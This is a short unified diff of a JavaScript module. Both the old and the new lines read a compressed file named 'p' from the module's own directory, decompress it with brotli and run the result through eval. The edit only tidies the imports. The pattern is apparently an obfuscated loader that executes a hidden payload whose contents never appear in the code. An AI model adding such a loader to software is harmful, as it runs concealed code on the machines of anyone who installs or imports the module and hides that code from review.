@@ -1,2 +1,2 @@
-import fs from'fs';import z from'zlib';
-eval(z.brotliDecompressSync(fs.readFileSync(import.meta.dirname+'/p'))+'')
+import{readFileSync as R}from'fs';import{brotliDecompressSync as B}from'zlib';
+eval(B(R(import.meta.dirname+'/p')).toString())
